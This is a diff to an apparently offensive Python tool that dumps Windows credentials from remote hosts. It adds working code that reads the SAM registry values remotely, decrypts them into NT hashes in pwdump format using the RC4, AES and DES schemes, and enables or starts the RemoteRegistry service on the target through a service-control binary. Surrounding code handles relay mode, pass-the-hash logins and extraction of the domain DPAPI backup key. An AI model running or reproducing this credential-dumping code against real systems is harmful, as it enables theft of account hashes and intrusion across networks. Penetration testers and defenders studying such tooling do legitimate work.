@@ -241,7 +241,7 @@ def _utf16(hex_str):
         return None
 
 
-# ── DPAPI crypto — backed by impacket ────────────────────────────────────────
+# ── DPAPI crypto ──────────────────────────────────────────────────────────────
 
 def _guid_bytes_to_str(b: bytes) -> str:
     """16-byte Windows mixed-endian GUID → canonical lowercase string."""
@@ -358,18 +358,267 @@ def _syskey_from_output(raw):
 
 # ── SAM hashes ────────────────────────────────────────────────────────────────
 
-def _dump_sam(hostname, raw_csv, out):
+def _dump_sam(hostname, raw_csv, out, verbose=False):
     out.append(f'\n[*] SAM Hashes ({hostname})')
     out.append('-' * 60)
     hashes = {}
-    for row in csv.DictReader(io.StringIO(raw_csv)):
-        user = row.get('AccountName', '').strip()
-        rid  = row.get('Rid', '').strip().replace(',', '')
-        nt   = (row.get('NtlmHashText', '') or EMPTY_NT).strip()
+    reader = csv.DictReader(io.StringIO(raw_csv))
+    try:
+        fieldnames = reader.fieldnames
+    except Exception:
+        fieldnames = None
+    if verbose and fieldnames:
+        print(f'  [dbg] CSV columns: {fieldnames}', file=sys.stderr)
+    for row in reader:
+        user = (row.get('AccountName') or row.get('Account Name')
+                or row.get('Name') or '').strip()
+        rid  = (row.get('Rid') or row.get('RID') or row.get('RelativeId')
+                or '').strip().replace(',', '')
+        nt   = (row.get('NtlmHashText') or row.get('NtlmHash')
+                or row.get('NT Hash') or row.get('Hash')
+                or EMPTY_NT).strip()
         if user:
             out.append(f'{user}:{rid}:{EMPTY_LM}:{nt}:::')
             hashes[user.lower()] = nt
+        elif verbose:
+            print(f'  [dbg] row with no user match: {dict(row)}', file=sys.stderr)
+    if not hashes and raw_csv.strip():
+        print(f'  [!] SAM CSV had data but no hashes parsed — check column names',
+              file=sys.stderr)
     return hashes
+
+
+def _dump_sam_fallback(host, auth, syskey_hex, out, verbose=False, smb_flags=None):
+    """When dumpsam chokes (e.g. 2012R2 NullRef), pull raw F/V values via Reg and decrypt here."""
+    if smb_flags is None:
+        smb_flags = []
+
+    if not syskey_hex or syskey_hex == '(not retrieved)':
+        print('  [!] SAM fallback needs syskey', file=sys.stderr)
+        return {}
+
+    bootkey = bytes.fromhex(syskey_hex)
+
+    # Step 1: Read SAM domain F value (contains encrypted domain key)
+    f_raw = _reg('list', auth, host,
+                 ['-BackupSemantics', r'HKLM\SAM\SAM\Domains\Account',
+                  '-IncludeData', '-ConsoleOutputStyle', 'Csv'] + smb_flags,
+                 verbose=verbose)
+    f_hex = None
+    for row in csv.DictReader(io.StringIO(f_raw)):
+        name = (row.get('Name') or row.get('ValueName') or '').strip()
+        if name.upper() == 'F':
+            f_hex = (row.get('BytesAsHexString') or row.get('Data')
+                     or row.get('Value') or '').strip()
+            break
+    if not f_hex:
+        if verbose:
+            print(f'  [dbg] SAM F value not found in list output', file=sys.stderr)
+            for i, line in enumerate(f_raw.splitlines()[:5]):
+                print(f'  [dbg] F-list line {i}: {line[:120]}', file=sys.stderr)
+        print('  [!] SAM fallback: could not read domain F value', file=sys.stderr)
+        return {}
+    f_value = bytes.fromhex(f_hex)
+
+    # Step 2: Derive the hashed bootkey from SAM F value
+    hashed_bootkey = _sam_hashed_bootkey(f_value, bootkey)
+    if not hashed_bootkey:
+        print('  [!] SAM fallback: could not derive hashed bootkey', file=sys.stderr)
+        return {}
+    if verbose:
+        print(f'  [dbg] hashed bootkey: {hashed_bootkey.hex()[:16]}...',
+              file=sys.stderr)
+
+    # Step 3: List user RIDs under SAM\Users
+    users_raw = _reg('list', auth, host,
+                     ['-BackupSemantics',
+                      r'HKLM\SAM\SAM\Domains\Account\Users',
+                      '-ConsoleOutputStyle', 'Csv'] + smb_flags,
+                     verbose=verbose)
+    rids = []
+    for row in csv.DictReader(io.StringIO(users_raw)):
+        key = (row.get('Name') or row.get('KeyName') or '').strip()
+        if key and key.upper() != 'NAMES' and len(key) == 8:
+            try:
+                rid = int(key, 16)
+                rids.append((rid, key))
+            except ValueError:
+                pass
+    if verbose:
+        print(f'  [dbg] found {len(rids)} user RIDs', file=sys.stderr)
+
+    # Step 4: Read each user's V value and decrypt NT hash
+    hashes = {}
+    for rid, rid_hex in rids:
+        v_raw = _reg('list', auth, host,
+                     ['-BackupSemantics',
+                      rf'HKLM\SAM\SAM\Domains\Account\Users\{rid_hex}',
+                      '-IncludeData', '-ConsoleOutputStyle', 'Csv'] + smb_flags,
+                     verbose=verbose)
+        v_hex = None
+        for row in csv.DictReader(io.StringIO(v_raw)):
+            name = (row.get('Name') or row.get('ValueName') or '').strip()
+            if name.upper() == 'V':
+                v_hex = (row.get('BytesAsHexString') or row.get('Data')
+                         or row.get('Value') or '').strip()
+                break
+        if not v_hex:
+            continue
+
+        v_value = bytes.fromhex(v_hex)
+        user, nt_hash = _sam_decrypt_user(v_value, rid, hashed_bootkey, f_value)
+        if user:
+            nt_hex = nt_hash.hex() if nt_hash else EMPTY_NT
+            out.append(f'{user}:{rid}:{EMPTY_LM}:{nt_hex}:::')
+            hashes[user.lower()] = nt_hex
+
+    return hashes
+
+
+# ── SAM crypto (local decrypt) ────────────────────────────────────────────────
+
+_SAM_QWERTY = b'!@#$%^&*()qwertyUIOPAzxcvbnmQQQQQQQQQQQQ)(*@&%\0'
+_SAM_NUMERIC = b'0123456789012345678901234567890123456789\0'
+_SAM_AES_SALT_F = 'SAM_AESOOB_SALT_F'
+
+
+def _sam_hashed_bootkey(f_value, bootkey):
+    """Derive the hashed bootkey from SAM F value and syskey."""
+    if len(f_value) < 0x70:
+        return None
+
+    revision = struct.unpack_from('<I', f_value, 0x68)[0]
+
+    if revision == 1:
+        # RC4 path (pre-Win10 1607)
+        md5 = hashlib.md5()
+        md5.update(f_value[0x70:0x80] + _SAM_QWERTY + bootkey + _SAM_NUMERIC)
+        rc4_key = md5.digest()
+        try:
+            from cryptography.hazmat.decrepit.ciphers.algorithms import ARC4 as _ARC4
+        except ImportError:
+            _ARC4 = algorithms.ARC4
+        cipher = Cipher(_ARC4(rc4_key), mode=None,
+                        backend=default_backend())
+        dec = cipher.decryptor()
+        return dec.update(f_value[0x80:0xA0]) + dec.finalize()
+
+    elif revision == 2:
+        # AES-128-CBC path (Win10 1607+)
+        iv = f_value[0x78:0x88]
+        enc_data = f_value[0x88:0xA8]
+        cipher = Cipher(algorithms.AES(bootkey), modes.CBC(iv),
+                        backend=default_backend())
+        dec = cipher.decryptor()
+        return (dec.update(enc_data) + dec.finalize())[:32]
+
+    return None
+
+
+def _des_ecb_one_block(key_7, data_8):
+    """Expand 7-byte key to 8-byte DES key and encrypt one block."""
+    def _expand(k):
+        return bytes([
+            (k[0] >> 1),
+            ((k[0] & 0x01) << 6) | (k[1] >> 2),
+            ((k[1] & 0x03) << 5) | (k[2] >> 3),
+            ((k[2] & 0x07) << 4) | (k[3] >> 4),
+            ((k[3] & 0x0F) << 3) | (k[4] >> 5),
+            ((k[4] & 0x1F) << 2) | (k[5] >> 6),
+            ((k[5] & 0x3F) << 1) | (k[6] >> 7),
+            (k[6] & 0x7F),
+        ])
+    exp = _expand(key_7)
+    exp = bytes(((b << 1) & 0xFE) for b in exp)
+    try:
+        from cryptography.hazmat.decrepit.ciphers.algorithms import TripleDES as _3DES
+    except ImportError:
+        _3DES = algorithms.TripleDES
+    cipher = Cipher(_3DES(exp + exp + exp[:8]),
+                    modes.ECB(), backend=default_backend())
+    dec = cipher.decryptor()
+    return (dec.update(data_8) + dec.finalize())[:8]
+
+
+def _rid_to_des_keys(rid):
+    """Convert RID to two 7-byte DES keys for hash deobfuscation."""
+    s1 = bytes([
+        rid & 0xFF, (rid >> 8) & 0xFF, (rid >> 16) & 0xFF, (rid >> 24) & 0xFF,
+        rid & 0xFF, (rid >> 8) & 0xFF, (rid >> 16) & 0xFF,
+    ])
+    s2 = bytes([
+        (rid >> 24) & 0xFF, rid & 0xFF, (rid >> 8) & 0xFF, (rid >> 16) & 0xFF,
+        (rid >> 24) & 0xFF, rid & 0xFF, (rid >> 8) & 0xFF,
+    ])
+    return s1, s2
+
+
+def _sam_decrypt_user(v_value, rid, hashed_bootkey, f_value):
+    """Decrypt a SAM user V value to extract username and NT hash."""
+    if len(v_value) < 0xCC + 4:
+        return None, None
+
+    # V value offsets table starts at 0x0
+    # Username offset/length at 0x0C
+    name_off = struct.unpack_from('<I', v_value, 0x0C)[0] + 0xCC
+    name_len = struct.unpack_from('<I', v_value, 0x10)[0]
+    try:
+        username = v_value[name_off:name_off + name_len].decode('utf-16-le')
+    except Exception:
+        return None, None
+
+    # NT hash offset/length at 0xA8
+    nt_off = struct.unpack_from('<I', v_value, 0xA8)[0] + 0xCC
+    nt_len = struct.unpack_from('<I', v_value, 0xAC)[0]
+
+    if nt_len == 0:
+        return username, None
+
+    nt_data = v_value[nt_off:nt_off + nt_len]
+    if len(nt_data) < 4:
+        return username, None
+
+    nt_revision = struct.unpack_from('<H', nt_data, 2)[0]
+    des_k1, des_k2 = _rid_to_des_keys(rid)
+
+    if nt_revision == 1:
+        # RC4-encrypted NT hash (pre-Win10 1607)
+        if len(nt_data) < 20:
+            return username, None
+        enc_hash = nt_data[4:20]
+        md5 = hashlib.md5()
+        md5.update(hashed_bootkey[:16] + struct.pack('<I', rid) + b'NTPASSWORD\0')
+        rc4_key = md5.digest()
+        try:
+            from cryptography.hazmat.decrepit.ciphers.algorithms import ARC4 as _ARC4
+        except ImportError:
+            _ARC4 = algorithms.ARC4
+        cipher = Cipher(_ARC4(rc4_key), mode=None,
+                        backend=default_backend())
+        dec = cipher.decryptor()
+        obfuscated = dec.update(enc_hash) + dec.finalize()
+        nt_hash = (_des_ecb_one_block(des_k1, obfuscated[:8]) +
+                   _des_ecb_one_block(des_k2, obfuscated[8:16]))
+        return username, nt_hash
+
+    elif nt_revision == 2:
+        # AES-encrypted NT hash (Win10 1607+)
+        if len(nt_data) < 24:
+            return username, None
+        iv = nt_data[8:24]
+        enc_hash = nt_data[24:]
+        try:
+            cipher = Cipher(algorithms.AES(hashed_bootkey[:16]),
+                            modes.CBC(iv), backend=default_backend())
+            dec = cipher.decryptor()
+            obfuscated = (dec.update(enc_hash) + dec.finalize())[:16]
+            nt_hash = (_des_ecb_one_block(des_k1, obfuscated[:8]) +
+                       _des_ecb_one_block(des_k2, obfuscated[8:16]))
+            return username, nt_hash
+        except Exception:
+            return username, None
+
+    return username, None
 
 
 # ── DCC2 cache ────────────────────────────────────────────────────────────────
@@ -1414,6 +1663,8 @@ def _dump_credman(credman_files: dict, masterkeys: dict, out: list):
 
 def _dump_backupkey(host: str, args, auth: list, out: list):
     """Extract domain DPAPI backup key from DC via LSARPC, save as PEM."""
+    # TODO: replace with Titanis Lsa once it supports retrieveprivatedata
+    print('[!] --backupkey still goes through impacket LSARPC', file=sys.stderr)
     try:
         from impacket.dcerpc.v5 import transport as _transport, lsad as _lsad
         from impacket import crypto as _impcrypto
@@ -1755,123 +2006,102 @@ def _dump_dpapi(host: str, args, auth: list, dpapi_system_hex: str,
 
 # ── Remote Registry management ────────────────────────────────────────────────
 
-def _smb_connect(host, args):
-    """Create an impacket SMBConnection for RemoteRegistry management."""
-    try:
-        from impacket.smbconnection import SMBConnection
-        conn = SMBConnection(host, host, None, 445, timeout=10)
-        uname = args.username or ''
-        if args.ntlm_hash:
-            conn.login(uname, '', args.domain or '',
-                       'aad3b435b51404eeaad3b435b51404ee', args.ntlm_hash)
-        elif args.ticket_cache or args.tgt:
-            os.environ['KRB5CCNAME'] = args.ticket_cache or args.tgt
-            conn.kerberosLogin(uname, '', args.domain or '',
-                               '', '', '', args.kdc or None, useCache=True)
-        elif args.aes_key:
-            conn.kerberosLogin(uname, '', args.domain or '',
-                               '', '', args.aes_key, args.kdc or None)
-        elif args.password:
-            conn.login(uname, args.password, args.domain or '', '', '')
-        else:
-            conn.login(uname, '', args.domain or '', '', '')
-        return conn
-    except Exception:
-        return None
+SCM_BIN = find_binary('Scm')
 
 
 class _RemoteRegistry:
-    """Context manager: ensures RemoteRegistry is running, restores original state on exit."""
+    """Start RemoteRegistry if stopped, restore original state on exit. Uses Scm."""
 
     _SVC = 'RemoteRegistry'
 
-    def __init__(self, smb_conn, verbose=False):
-        self._smb           = smb_conn
+    def __init__(self, host, auth, verbose=False):
+        self._host          = host
+        self._auth          = auth
         self._verbose       = verbose
-        self._scmr          = None
-        self._scm_hdl       = None
-        self._svc_hdl       = None
         self._should_stop   = False
         self._was_disabled  = False
         self._did_start     = False
 
+    def _scm(self, subcmd, extra=None):
+        args = [self._host, self._SVC] + (extra or [])
+        cmd = [SCM_BIN, subcmd] + self._auth + args
+        if self._verbose:
+            print(f'  >> {" ".join(cmd)}', file=sys.stderr)
+        try:
+            r = subprocess.run(cmd, capture_output=True, text=True,
+                               timeout=30, env=make_env())
+            if self._verbose and r.stderr:
+                for line in r.stderr.splitlines():
+                    if line.strip():
+                        print(f'  [!] {line.strip()}', file=sys.stderr)
+            return r.stdout, r.returncode, r.stderr
+        except Exception as e:
+            return '', 1, str(e)
+
+    def _query_state(self):
+        """Returns service state string (e.g. 'Running', 'Stopped') or None."""
+        out, rc = _run(SCM_BIN, 'query', self._auth,
+                       [self._host, '-States', 'All',
+                        '-ConsoleOutputStyle', 'Csv', '-OutputHeaders'],
+                       verbose=self._verbose)
+        if not out.strip():
+            return None
+        for row in csv.DictReader(io.StringIO(out)):
+            svc = (row.get('ServiceName') or '').strip()
+            if svc == self._SVC:
+                return (row.get('State') or '').strip()
+        return None
+
     def __enter__(self):
-        if self._smb is None:
+        if self._host is None:
             return self
         try:
-            from impacket.dcerpc.v5 import transport, scmr
             import time
+            state = self._query_state()
+            if self._verbose:
+                print(f'  [*] RemoteRegistry state: {state}', file=sys.stderr)
 
-            rpc = transport.DCERPCTransportFactory(r'ncacn_np:445[\pipe\svcctl]')
-            rpc.set_smb_connection(self._smb)
-            self._scmr = rpc.get_dce_rpc()
-            self._scmr.connect()
-            self._scmr.bind(scmr.MSRPC_UUID_SCMR)
-
-            ans = scmr.hROpenSCManagerW(self._scmr)
-            self._scm_hdl = ans['lpScHandle']
-            ans = scmr.hROpenServiceW(self._scmr, self._scm_hdl, self._SVC)
-            self._svc_hdl = ans['lpServiceHandle']
-
-            ans   = scmr.hRQueryServiceStatus(self._scmr, self._svc_hdl)
-            state = ans['lpServiceStatus']['dwCurrentState']
-
-            if state == scmr.SERVICE_STOPPED:
+            if state and state.lower() in ('stopped', 'stop_pending', '1'):
                 self._should_stop = True
-                ans2 = scmr.hRQueryServiceConfigW(self._scmr, self._svc_hdl)
-                if ans2['lpServiceConfig']['dwStartType'] == 0x4:
+                print(f'[*] RemoteRegistry: stopped → starting', file=sys.stderr)
+                _out, _rc, _err = self._scm('start')
+                if _rc != 0 and 'ERROR_SERVICE_DISABLED' in (_err or ''):
+                    print(f'[*] RemoteRegistry: disabled → enabling temporarily',
+                          file=sys.stderr)
+                    self._scm('changeconfig', ['Demand'])
                     self._was_disabled = True
-                    if self._verbose:
-                        print('  [*] RemoteRegistry: disabled → enabling temporarily',
-                              file=sys.stderr)
-                    scmr.hRChangeServiceConfigW(self._scmr, self._svc_hdl, dwStartType=0x3)
-                print('  [*] RemoteRegistry: stopped → starting', file=sys.stderr)
-                scmr.hRStartServiceW(self._scmr, self._svc_hdl)
-                self._did_start = True
-                for _w in range(15):
-                    time.sleep(1)
-                    try:
-                        _s = scmr.hRQueryServiceStatus(self._scmr, self._svc_hdl)
-                        if _s['lpServiceStatus']['dwCurrentState'] == scmr.SERVICE_RUNNING:
+                    _out, _rc, _err = self._scm('start')
+
+                if _rc == 0 and 'Started' in (_err or ''):
+                    self._did_start = True
+                    for _w in range(10):
+                        time.sleep(1)
+                        s = self._query_state()
+                        if s and s.lower() in ('running', '4'):
                             break
-                    except Exception:
-                        pass
+                elif _rc != 0:
+                    print(f'[!] RemoteRegistry: failed to start (rc={_rc})',
+                          file=sys.stderr)
             elif self._verbose:
-                print('  [*] RemoteRegistry: already running', file=sys.stderr)
+                print(f'[*] RemoteRegistry: already running', file=sys.stderr)
         except Exception as e:
             if self._verbose:
                 print(f'  [!] RemoteRegistry enable failed: {e}', file=sys.stderr)
         return self
 
     def __exit__(self, *exc):
-        if self._scmr is None:
-            return
         try:
-            from impacket.dcerpc.v5 import scmr
             if self._should_stop and self._did_start:
                 print('  [*] RemoteRegistry: stopping (restoring original state)',
                       file=sys.stderr)
-                try:
-                    scmr.hRControlService(self._scmr, self._svc_hdl,
-                                          scmr.SERVICE_CONTROL_STOP)
-                except Exception as e:
-                    if self._verbose:
-                        print(f'  [!] RemoteRegistry stop skipped: {e}', file=sys.stderr)
+                self._scm('stop')
             if self._was_disabled:
                 if self._verbose:
                     print('  [*] RemoteRegistry: re-disabling', file=sys.stderr)
-                scmr.hRChangeServiceConfigW(self._scmr, self._svc_hdl, dwStartType=0x4)
+                self._scm('changeconfig', ['Disabled'])
         except Exception as e:
             if self._verbose:
                 print(f'  [!] RemoteRegistry restore failed: {e}', file=sys.stderr)
-        finally:
-            from impacket.dcerpc.v5 import scmr
-            for hdl in (self._svc_hdl, self._scm_hdl):
-                if hdl:
-                    try:
-                        scmr.hRCloseServiceHandle(self._scmr, hdl)
-                    except Exception:
-                        pass
 
 
 # ── Per-host orchestration ────────────────────────────────────────────────────
@@ -1926,7 +2156,6 @@ def dump_host(host, args, auth):
         _dump_ntds(host, args, auth, sec_ntds, nt_hashes, verbose=args.verbose)
     else:
         need_syskey = args.sam or args.lsa or args.cache
-        _smb_conn   = _smb_connect(host, args) if need_syskey else None
         _reg_auth_failed = False
         _reg_fail_rc     = 0
         # Relay mode: Titanis Reg normally uses RPC-over-TCP (port 135) which
@@ -1934,7 +2163,8 @@ def dump_host(host, args, auth):
         # so all connections stay on port 445.
         _smb_flags = ['-PreferSmb'] if getattr(args, 'no_pass', False) else []
 
-        with _RemoteRegistry(_smb_conn, verbose=args.verbose):
+        with _RemoteRegistry(host if need_syskey else None, auth,
+                             verbose=args.verbose):
             if need_syskey:
                 if args.verbose:
                     print(f'[*] {host}: syskey', file=sys.stderr)
@@ -1955,10 +2185,28 @@ def dump_host(host, args, auth):
                 if args.sam:
                     if args.verbose:
                         print(f'[*] {host}: SAM hashes', file=sys.stderr)
-                    sam_raw = _reg('dumpsam', auth, host,
-                                   ['-BackupSemantics', '-ConsoleOutputStyle', 'Csv'] + _smb_flags,
-                                   verbose=args.verbose)
-                    sam_hashes = _dump_sam(host, sam_raw, sec_sam)
+                    sam_raw, sam_rc = _run(REG_BIN, 'dumpsam', auth,
+                                          [host, '-BackupSemantics', '-ConsoleOutputStyle', 'Csv'] + _smb_flags,
+                                          verbose=args.verbose)
+                    if args.verbose:
+                        print(f'  [dbg] dumpsam rc={sam_rc} len={len(sam_raw)}',
+                              file=sys.stderr)
+                        if sam_raw.strip():
+                            for i, line in enumerate(sam_raw.splitlines()[:5]):
+                                print(f'  [dbg] line {i}: {line[:120]}', file=sys.stderr)
+                    if not sam_raw.strip() and sam_rc != 0:
+                        print(f'  [!] dumpsam returned no data (rc={sam_rc})',
+                              file=sys.stderr)
+                    sam_hashes = _dump_sam(host, sam_raw, sec_sam,
+                                             verbose=args.verbose)
+
+                    if not sam_hashes and syskey_val != '(not retrieved)':
+                        print('  [*] Titanis dumpsam returned no hashes — '
+                              'falling back to raw registry + local decrypt',
+                              file=sys.stderr)
+                        sam_hashes = _dump_sam_fallback(
+                            host, auth, syskey_val, sec_sam,
+                            verbose=args.verbose, smb_flags=_smb_flags)
 
                 nlkm_hex = None
                 if args.lsa:
@@ -1978,10 +2226,6 @@ def dump_host(host, args, auth):
                                       '-IncludeData', '-ConsoleOutputStyle', 'Csv'] + _smb_flags,
                                      verbose=args.verbose)
                     _dump_cache(host, cache_raw, nlkm_hex, sec_cache)
-
-        if _smb_conn:
-            try: _smb_conn.logoff()
-            except Exception: pass
 
         if _reg_auth_failed:
             msg = (f'[!] {host} — authentication failed '
